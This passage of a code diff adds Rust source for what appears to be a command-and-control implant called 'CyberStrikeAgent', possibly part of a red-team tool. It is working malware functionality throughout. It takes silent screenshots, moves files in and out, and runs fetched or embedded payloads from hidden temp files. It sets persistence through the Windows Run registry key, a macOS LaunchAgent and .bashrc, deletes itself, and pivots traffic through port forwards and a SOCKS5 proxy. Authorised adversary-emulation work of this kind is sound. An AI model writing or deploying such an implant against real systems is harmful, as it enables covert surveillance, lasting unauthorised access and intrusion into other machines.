+            let mut outcome = TaskOutcome::success(format!(
+                "downloaded {} bytes from {}",
+                data.len(),
+                candidate.display()
+            ));
+            outcome.blob_b64 = STANDARD.encode(data);
+            outcome.blob_suffix = suffix;
+            outcome
+        }
+        Err(error) => TaskOutcome::failure(error.to_string()),
+    }
+}
+
+fn task_upload(
+    remote_path: &str,
+    file_id: &str,
+    fetch_file: &mut dyn FnMut(&str) -> Result<Vec<u8>, String>,
+) -> TaskOutcome {
+    if remote_path.trim().is_empty() || file_id.trim().is_empty() {
+        return TaskOutcome::failure("remote_path or file_id is empty");
+    }
+    let data = match fetch_file(file_id) {
+        Ok(data) => data,
+        Err(error) => return TaskOutcome::failure(error),
+    };
+    let path = PathBuf::from(remote_path);
+    if let Some(parent) = path.parent().filter(|parent| !parent.as_os_str().is_empty()) {
+        if let Err(error) = fs::create_dir_all(parent) {
+            return TaskOutcome::failure(error.to_string());
+        }
+    }
+    match fs::write(&path, &data) {
+        Ok(_) => TaskOutcome::success(format!("uploaded {} bytes to {}", data.len(), path.display())),
+        Err(error) => TaskOutcome::failure(error.to_string()),
+    }
+}
+
+fn task_screenshot() -> TaskOutcome {
+    let path = env::temp_dir().join(format!(".csai-{}.png", std::process::id()));
+    let output = if cfg!(target_os = "windows") {
+        let script = "Add-Type -AssemblyName System.Windows.Forms; Add-Type -AssemblyName System.Drawing; $b=New-Object System.Drawing.Bitmap([System.Windows.Forms.Screen]::PrimaryScreen.Bounds.Width,[System.Windows.Forms.Screen]::PrimaryScreen.Bounds.Height); $g=[System.Drawing.Graphics]::FromImage($b); $g.CopyFromScreen([System.Windows.Forms.Screen]::PrimaryScreen.Bounds.Location,[System.Drawing.Point]::Empty,$b.Size); $b.Save($args[0],[System.Drawing.Imaging.ImageFormat]::Png); $g.Dispose(); $b.Dispose()";
+        Command::new("powershell")
+            .args(["-NoProfile", "-NonInteractive", "-Command", script, &path.to_string_lossy()])
+            .output()
+    } else if cfg!(target_os = "macos") {
+        Command::new("screencapture")
+            .args(["-x", &path.to_string_lossy()])
+            .output()
+    } else {
+        Command::new("import")
+            .args(["-window", "root", &path.to_string_lossy()])
+            .output()
+    };
+    let output = match output {
+        Ok(output) if output.status.success() => output,
+        Ok(output) => {
+            return TaskOutcome::failure(
+                String::from_utf8_lossy(&output.stderr).trim().to_owned(),
+            );
+        }
+        Err(error) => return TaskOutcome::failure(error.to_string()),
+    };
+    let data = match fs::read(&path) {
+        Ok(data) => data,
+        Err(error) => return TaskOutcome::failure(error.to_string()),
+    };
+    let _ = fs::remove_file(&path);
+    let mut outcome = TaskOutcome::success(format!(
+        "screenshot captured ({} bytes, command status {})",
+        data.len(),
+        output.status
+    ));
+    outcome.blob_b64 = STANDARD.encode(data);
+    outcome.blob_suffix = ".png".into();
+    outcome
+}
+
+fn task_sleep(seconds: Option<&Value>, jitter: Option<&Value>) -> TaskOutcome {
+    let seconds = seconds.and_then(Value::as_u64).or_else(|| seconds.and_then(Value::as_i64).and_then(|value| u64::try_from(value).ok()));
+    let jitter = jitter.and_then(Value::as_u64).or_else(|| jitter.and_then(Value::as_i64).and_then(|value| u64::try_from(value).ok()));
+    let mut state = settings().lock().unwrap_or_else(|error| error.into_inner());
+    if let Some(seconds) = seconds.filter(|value| *value > 0) {
+        state.0 = seconds;
+    }
+    if let Some(jitter) = jitter {
+        state.1 = jitter.min(100);
+    }
+    TaskOutcome::success(format!(
+        "sleep set to {}s (jitter {}%)",
+        state.0, state.1
+    ))
+}
+
+fn task_load_assembly(
+    encoded: &str,
+    file_id: &str,
+    args: &str,
+    fetch_file: &mut dyn FnMut(&str) -> Result<Vec<u8>, String>,
+) -> TaskOutcome {
+    let data = if !encoded.is_empty() {
+        match STANDARD.decode(encoded) {
+            Ok(data) => data,
+            Err(error) => return TaskOutcome::failure(error.to_string()),
+        }
+    } else if !file_id.is_empty() {
+        match fetch_file(file_id) {
+            Ok(data) => data,
+            Err(error) => return TaskOutcome::failure(error),
+        }
+    } else {
+        return TaskOutcome::failure("data or file_id is required");
+    };
+    let path = env::temp_dir().join(format!(
+        ".csai-{}-{}",
+        std::process::id(),
+        now_ms()
+    ));
+    if let Err(error) = fs::write(&path, &data) {
+        return TaskOutcome::failure(error.to_string());
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let _ = fs::set_permissions(&path, fs::Permissions::from_mode(0o700));
+    }
+    let output = Command::new(&path)
+        .args(args.split_whitespace())
+        .current_dir(current_cwd().lock().map(|value| value.clone()).unwrap_or_else(|_| PathBuf::from(".")))
+        .output();
+    let _ = fs::remove_file(&path);
+    match output {
+        Ok(output) if output.status.success() => {
+            TaskOutcome::success(String::from_utf8_lossy(&output.stdout).into_owned())
+        }
+        Ok(output) => TaskOutcome {
+            output: output.stdout,
+            error: Some(String::from_utf8_lossy(&output.stderr).trim().to_owned()),
+            blob_b64: String::new(),
+            blob_suffix: String::new(),
+            exit: false,
+            delete_self: false,
+        },
+        Err(error) => TaskOutcome::failure(error.to_string()),
+    }
+}
+
+fn task_persist(method: &str) -> TaskOutcome {
+    let executable = current_exe();
+    if executable == "unknown" {
+        return TaskOutcome::failure("cannot determine executable path");
+    }
+    let method = if method.is_empty() { "auto" } else { method };
+    if cfg!(target_os = "windows") {
+        if method == "auto" || method == "registry" {
+            let output = Command::new("reg")
+                .args([
+                    "add",
+                    r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
+                    "/v",
+                    "CyberStrikeAgent",
+                    "/t",
+                    "REG_SZ",
+                    "/d",
+                    &executable,
+                    "/f",
+                ])
+                .output();
+            return match output {
+                Ok(output) if output.status.success() => TaskOutcome::success("persistence installed via registry"),
+                Ok(output) => TaskOutcome::failure(String::from_utf8_lossy(&output.stderr).into_owned()),
+                Err(error) => TaskOutcome::failure(error.to_string()),
+            };
+        }
+    } else if cfg!(target_os = "macos") && (method == "auto" || method == "launchagent") {
+        let home = env::var("HOME").unwrap_or_default();
+        let directory = PathBuf::from(home).join("Library/LaunchAgents");
+        if fs::create_dir_all(&directory).is_err() {
+            return TaskOutcome::failure("cannot create LaunchAgents directory");
+        }
+        let plist = directory.join("com.cyberstrike.agent.plist");
+        let body = format!(
+            "<?xml version=\"1.0\" encoding=\"UTF-8\"?><plist version=\"1.0\"><dict><key>Label</key><string>com.cyberstrike.agent</string><key>ProgramArguments</key><array><string>{}</string></array><key>RunAtLoad</key><true/></dict></plist>",
+            executable.replace('&', "&amp;").replace('<', "&lt;")
+        );
+        return match fs::write(&plist, body) {
+            Ok(_) => TaskOutcome::success(format!("persistence installed at {}", plist.display())),
+            Err(error) => TaskOutcome::failure(error.to_string()),
+        };
+    } else if method == "auto" || method == "bashrc" {
+        let home = env::var("HOME").unwrap_or_default();
+        let profile = PathBuf::from(home).join(".bashrc");
+        let line = format!("\n(nohup '{}' >/dev/null 2>&1 &) # cs\n", executable.replace('\'', "'\\''"));
+        return match fs::OpenOptions::new().create(true).append(true).open(profile).and_then(|mut file| file.write_all(line.as_bytes())) {
+            Ok(_) => TaskOutcome::success("persistence installed via .bashrc"),
+            Err(error) => TaskOutcome::failure(error.to_string()),
+        };
+    }
+    TaskOutcome::failure("persistence method is not supported on this platform")
+}
+
+fn schedule_self_delete() {
+    if let Ok(path) = env::current_exe() {
+        thread::spawn(move || {
+            thread::sleep(Duration::from_secs(2));
+            let _ = fs::remove_file(path);
+        });
+    }
+}
+
+fn task_port_forward(action: &str, local_port: u16, remote_host: &str, remote_port: u16) -> TaskOutcome {
+    static FORWARDS: OnceLock<Mutex<HashMap<u16, Arc<AtomicBool>>>> = OnceLock::new();
+    let forwards = FORWARDS.get_or_init(|| Mutex::new(HashMap::new()));
+    if action == "stop" {
+        if let Some(stop) = forwards.lock().unwrap_or_else(|error| error.into_inner()).remove(&local_port) {
+            stop.store(true, Ordering::SeqCst);
+            let _ = TcpStream::connect(("127.0.0.1", local_port));
+        }
+        return TaskOutcome::success(format!("port forward on :{local_port} stopped"));
+    }
+    if local_port == 0 || remote_host.is_empty() || remote_port == 0 {
+        return TaskOutcome::failure("local_port, remote_host, remote_port required");
+    }
+    let listener = match TcpListener::bind(("127.0.0.1", local_port)) {
+        Ok(listener) => listener,
+        Err(error) => return TaskOutcome::failure(error.to_string()),
+    };
+    let stop = Arc::new(AtomicBool::new(false));
+    let stop_flag = Arc::clone(&stop);
+    let remote = format!("{remote_host}:{remote_port}");
+    forwards.lock().unwrap_or_else(|error| error.into_inner()).insert(local_port, stop);
+    thread::spawn(move || {
+        for client in listener.incoming().flatten() {
+            if stop_flag.load(Ordering::SeqCst) {
+                break;
+            }
+            let remote = remote.clone();
+            thread::spawn(move || {
+                if let Ok(upstream) = TcpStream::connect(remote) {
+                    bridge_streams(client, upstream);
+                }
+            });
+        }
+    });
+    TaskOutcome::success(format!("port forward 127.0.0.1:{local_port} -> {remote_host}:{remote_port} started"))
+}
+
+fn task_socks_start(port: u16) -> TaskOutcome {
+    static SOCKS: OnceLock<Mutex<Option<(u16, Arc<AtomicBool>)>>> = OnceLock::new();
+    let state = SOCKS.get_or_init(|| Mutex::new(None));
+    let port = if port == 0 { 1080 } else { port };
+    if state.lock().unwrap_or_else(|error| error.into_inner()).is_some() {
+        return TaskOutcome::failure("socks proxy already running");
+    }
+    let listener = match TcpListener::bind(("127.0.0.1", port)) {
+        Ok(listener) => listener,
+        Err(error) => return TaskOutcome::failure(error.to_string()),
+    };
+    let stop = Arc::new(AtomicBool::new(false));
+    *state.lock().unwrap_or_else(|error| error.into_inner()) = Some((port, Arc::clone(&stop)));
+    thread::spawn(move || {
+        for client in listener.incoming().flatten() {
+            if stop.load(Ordering::SeqCst) {
+                break;
+            }
+            thread::spawn(move || handle_socks5(client));
+        }
+    });
+    TaskOutcome::success(format!("SOCKS5 proxy started on 127.0.0.1:{port}"))
+}
+
+fn stop_socks() -> TaskOutcome {
+    static SOCKS: OnceLock<Mutex<Option<(u16, Arc<AtomicBool>)>>> = OnceLock::new();
+    let state = SOCKS.get_or_init(|| Mutex::new(None));
+    if let Some((port, stop)) = state.lock().unwrap_or_else(|error| error.into_inner()).take() {
+        stop.store(true, Ordering::SeqCst);
+        let _ = TcpStream::connect(("127.0.0.1", port));
+    }
+    TaskOutcome::success("SOCKS5 proxy stopped")
+}
+
+fn handle_socks5(mut client: TcpStream) {
+    let mut header = [0u8; 2];
+    if client.read_exact(&mut header).is_err() || header[0] != 5 {
+        return;
+    }
+    let mut methods = vec![0u8; header[1] as usize];
+    if client.read_exact(&mut methods).is_err() {
+        return;
+    }
+    if client.write_all(&[5, 0]).is_err() {
+        return;
+    }
+    let mut request = [0u8; 4];
+    if client.read_exact(&mut request).is_err() || request[0] != 5 || request[1] != 1 {
+        let _ = client.write_all(&[5, 7, 0, 1, 0, 0, 0, 0, 0, 0]);
+        return;
+    }
+    let target = match request[3] {
+        1 => {
+            let mut tail = [0u8; 6];
+            if client.read_exact(&mut tail).is_err() {
+                return;
+            }
+            format!(
+                "{}.{}.{}.{}:{}",
+                tail[0],
+                tail[1],
+                tail[2],
+                tail[3],
+                u16::from_be_bytes([tail[4], tail[5]])
+            )
+        }
+        3 => {
+            let mut length = [0u8; 1];
+            if client.read_exact(&mut length).is_err() {
+                return;
+            }
+            let mut domain = vec![0u8; length[0] as usize];
+            let mut port = [0u8; 2];
+            if client.read_exact(&mut domain).is_err() || client.read_exact(&mut port).is_err() {
+                return;
+            }
+            format!(
+                "{}:{}",
+                String::from_utf8_lossy(&domain),
+                u16::from_be_bytes(port)
+            )
+        }
+        4 => {
+            let mut tail = [0u8; 18];
+            if client.read_exact(&mut tail).is_err() {
+                return;
+            }
+            let ip = std::net::Ipv6Addr::from(<[u8; 16]>::try_from(&tail[..16]).unwrap());
+            format!("[{ip}]:{}", u16::from_be_bytes([tail[16], tail[17]]))
+        }
+        _ => {
+            let _ = client.write_all(&[5, 8, 0, 1, 0, 0, 0, 0, 0, 0]);
+            return;
+        }
+    };
+    let upstream = match TcpStream::connect(&target) {
+        Ok(stream) => stream,
+        Err(_) => {
+            let _ = client.write_all(&[5, 5, 0, 1, 0, 0, 0, 0, 0, 0]);
+            return;
+        }
+    };
+    if client.write_all(&[5, 0, 0, 1, 0, 0, 0, 0, 0, 0]).is_err() {
+        return;
+    }
+    bridge_streams(client, upstream);
+}
+
+fn bridge_streams(client: TcpStream, upstream: TcpStream) {
+    let (Ok(mut client_reader), Ok(mut upstream_reader)) =
+        (client.try_clone(), upstream.try_clone())
+    else {
+        return;
+    };
+    let mut upstream_writer = upstream;
+    let mut client_writer = client;
+    let first = thread::spawn(move || {
+        let _ = std::io::copy(&mut client_reader, &mut upstream_writer);
+        let _ = upstream_writer.shutdown(Shutdown::Write);
+    });
+    let second = thread::spawn(move || {
+        let _ = std::io::copy(&mut upstream_reader, &mut client_writer);
+        let _ = client_writer.shutdown(Shutdown::Write);
+    });
+    let _ = first.join();
+    let _ = second.join();
+}
